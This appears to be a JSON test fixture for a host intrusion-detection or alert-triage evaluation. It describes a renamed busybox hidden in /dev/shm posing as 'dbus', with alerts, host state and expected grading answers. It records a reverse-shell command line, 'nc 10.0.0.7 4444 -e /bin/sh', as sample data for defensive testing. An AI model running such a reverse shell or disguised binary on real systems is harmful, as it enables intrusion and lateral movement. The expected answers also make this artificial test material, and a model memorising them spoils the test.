@@ -1,0 +1,91 @@
+{
+  "name": "m14-busybox-renamed-lateral",
+  "description": "A busybox copy renamed dbus in a hidden /dev/shm directory opens a connection to another internal host on 4444 and stays up, detached to init.",
+  "label": "malicious",
+  "alerts": [
+    {
+      "time": "2026-12-20T20:30:15.000Z",
+      "kind": "novel_exec",
+      "score": 4,
+      "signals": [
+        "new_binary",
+        "suspicious_path",
+        "new_lineage"
+      ],
+      "pid": 3410,
+      "ppid": 3400,
+      "uid": 1000,
+      "parent": "sh",
+      "comm": "dbus",
+      "path": "/dev/shm/.d/dbus",
+      "message": "novel exec: sh -> /dev/shm/.d/dbus"
+    },
+    {
+      "time": "2026-12-20T20:30:15.400Z",
+      "kind": "novel_connect",
+      "score": 7,
+      "signals": [
+        "new_dest_port",
+        "after_novel_exec"
+      ],
+      "pid": 3410,
+      "uid": 1000,
+      "root_pid": 3410,
+      "comm": "dbus",
+      "dest": "10.0.0.7:4444",
+      "root_path": "/dev/shm/.d/dbus",
+      "message": "novel connect: dbus -> 10.0.0.7:4444"
+    }
+  ],
+  "host": {
+    "processes": {
+      "3410": {
+        "ppid": 1,
+        "name": "dbus",
+        "state": "S (sleeping)",
+        "uid": "1000",
+        "cmdline": "dbus nc 10.0.0.7 4444 -e /bin/sh",
+        "exe": "/dev/shm/.d/dbus"
+      },
+      "1": {
+        "ppid": 0,
+        "name": "systemd",
+        "state": "S (sleeping)",
+        "uid": "0",
+        "cmdline": "/sbin/init",
+        "exe": "/usr/lib/systemd/systemd"
+      }
+    },
+    "files": {
+      "/dev/shm/.d/dbus": {
+        "kind": "file",
+        "perm": "0755",
+        "size": 1131168,
+        "mtime": "2026-12-20T20:30:14Z",
+        "uid": 1000,
+        "gid": 1000,
+        "sha256": "8e0b806e495c55053f6a42ff8c4046f1563ebb23c994522e9873eb1b2ea6a7c1"
+      }
+    },
+    "known_hashes": {
+      "602e958702f97228b676570709936d49c6182982516bd07cb8ada4001281f396": "/usr/bin/dash (dash 0.5.12-6ubuntu5)",
+      "4693c4ce96ac0168f1a7fb77d1dcc7c54cf0b8e83ec2c9d4f4e7131c5a8d8278": "/usr/bin/curl (curl 8.5.0-2ubuntu10.6)",
+      "8e0b806e495c55053f6a42ff8c4046f1563ebb23c994522e9873eb1b2ea6a7c1": "/usr/bin/busybox (busybox 1:1.36.1-6ubuntu3)"
+    }
+  },
+  "expect": {
+    "severity": [
+      "high",
+      "critical"
+    ],
+    "running": [
+      {
+        "pid": 3410,
+        "running": true
+      }
+    ],
+    "cite_hashes": [
+      "8e0b806e495c55053f6a42ff8c4046f1563ebb23c994522e9873eb1b2ea6a7c1"
+    ]
+  }
+}
